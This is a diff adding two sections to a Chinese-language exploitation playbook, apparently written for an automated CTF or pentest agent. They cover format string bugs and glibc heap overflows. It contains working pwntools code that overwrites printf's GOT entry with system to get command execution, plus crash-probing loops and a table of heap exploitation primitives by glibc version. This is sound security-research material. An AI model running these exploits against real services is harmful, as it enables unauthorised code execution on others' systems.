@@ -215,3 +215,94 @@ exec -a "$(python3 -c 'import sys; sys.stdout.buffer.write(b"A"*14 + b"\xc0\xf5\
 - GDB 调试或实际执行中，目标程序的内部缓冲区成功接收来自自定义 `argv[0]` 的长 Payload 并触发内存覆盖，而非固定程序名字符串。
 
 
+
+---
+
+## 格式化字符串漏洞 (Format String) <a id="format-string"></a>
+`[ExpeL Confidence: 2 | Hits: 0]`
+
+### 1. 适用场景
+- 反汇编中 `printf(buf)` / `fprintf(fp, buf)` / `syslog(...buf)` **只有一个参数**，格式串由用户控制；
+- 输入 `%x`/`%p`/`%s` 后回显异常（泄露栈内容、输出变长、崩溃）。
+
+### 2. 标准排查作业流 (SOP)
+
+```bash
+checksec --file=./<BIN>
+objdump -d -M intel ./<BIN> | grep -B2 -A2 'call.*<printf@plt>'
+strings -a ./<BIN> | grep -E '%[0-9]*\$?(x|p|s|n)' | head
+
+# 找参数偏移：标记 0x41414141 出现在第几个 %p
+./<BIN> 'AAAA.%p.%p.%p.%p.%p.%p.%p.%p.%p.%p'
+# 或 32 位下用 %x 序列；命中后改用直接参数访问 %k$p
+```
+
+```python
+from pwn import *
+context.binary = elf = ELF('./<BIN>')
+p = process('./<BIN>')
+p.sendline(b'AAAA' + b'.%p' * 12)          # 找到标记所在偏移 k
+p.recvuntil(b'AAAA')
+# 读：payload = p64(addr) + f'%{k}$s'.encode()
+# 写：把 printf@got 改成 system@plt（非 Full RELRO 时）
+payload = fmtstr_payload(k, {elf.got['printf']: elf.plt['system']}, write_size='short')
+p.sendline(payload)
+p.sendline(b'id')                          # 下一次 printf("id") 变成 system("id")
+```
+
+### 3. 验证判据 (Oracle)
+- `%k$p` 返回 `0x41414141`（自己的标记）→ 确认参数偏移可控；
+- 改写 GOT/返回地址后，原本的 `printf`/函数调用变成命令执行回显。
+
+### 4. 注意事项与限制
+- `Full RELRO` 时 GOT 只读 → 改栈返回地址、`.fini_array` 或 `__free_hook`（glibc ≤2.33）；
+- PIE 开启时需先泄露模块基址；64 位下 `%n` 一次写 8 字节，通常用 `%hn` 分段写；
+- 写操作一次成型，失败即崩溃服务：**必须本地先验证**，再打远程；
+- 与栈溢出并存时优先栈溢出（原语更直接、预算更可控）。
+
+---
+
+## 堆溢出与 glibc 分配器原语 (Heap Overflow) <a id="heap-overflow"></a>
+`[ExpeL Confidence: 2 | Hits: 2]`
+
+### 1. 适用场景
+- 超长输入触发 `SIGABRT`（RC=134）而非 `SIGSEGV`（RC=139），或反汇编呈 `malloc → 写入 → free` 模式；
+- 程序处理消息/记录/上传内容等可变长数据，且长度校验缺失。
+
+### 2. 标准排查作业流 (SOP)
+
+```bash
+# 1) 确认堆溢出特征：134 = glibc 检测到堆元数据损坏并 abort；139 = 越界访存
+for n in 64 256 512 1024 2048 4096; do
+  python3 -c "print('A'*$n)" | timeout 5 ./<BIN> >/dev/null 2>&1; echo "len=$n rc=$?"
+done
+
+# 2) 环境信息（决定可用原语）
+ldd --version | head -2
+strings -a /lib/x86_64-linux-gnu/libc.so.6 | grep -m1 'GNU C Library'
+checksec --file=./<BIN>
+
+# 3) 本地分析：关闭 tcache / 开启 malloc 检查做对照
+MALLOC_CHECK_=3 GLIBC_TUNABLES=glibc.malloc.tcache_count=0 ./<BIN>
+gdb -q -batch -ex 'run < /tmp/payload' -ex 'bt' -ex 'info proc mappings' ./<BIN>
+```
+
+原语选择（按 glibc 版本）：
+
+| glibc | 可用目标 | 说明 |
+| :--- | :--- | :--- |
+| <2.26 | fastbin dup / unsafe unlink / House of Force | 无 tcache，元数据校验较弱 |
+| 2.26–2.31 | tcache poisoning + `__free_hook`/`__malloc_hook` | 无 safe-linking，改 fd 即可 |
+| 2.32–2.33 | tcache poisoning（需 heap 泄露解 safe-linking）+ hooks | `PROTECT_PTR = (pos>>12) ^ ptr` |
+| ≥2.34 | 无 hooks，转 FSOP（`_IO_FILE` vtable）/ `exit_funcs` | 需 libc 基址，布局复杂 |
+
+tcache poisoning 的最小前提：溢出能覆盖**已 free chunk 的 fd**（或存在 UAF）；流程为「free 一个同 size chunk → 改其 fd 指向目标 → malloc 两次 → 第二次返回目标并写入」。
+
+### 3. 预算与止损（10 分钟硬约束）
+- 先做**识别与证据固定**（崩溃信号、malloc/free 调用、libc 版本），再谈利用；
+- 若 15 分钟内拿不到 libc/heap 泄露，或目标 glibc ≥2.34 且无现成 FSOP 链，**立即停止并登记**「堆溢出已确认、利用未完成」；
+- 严禁盲试偏移与全量 gadget；存在栈溢出路径时优先栈溢出（成本低一个数量级）。
+
+### 4. 验证判据 (Oracle)
+- 识别：同一输入在阈值前后 RC 由 `0/139` 变为 `134`，且 gdb `bt` 落在 `malloc/free`；
+- 利用：控制返回地址/函数指针后执行 `id`，或读出目标文件。
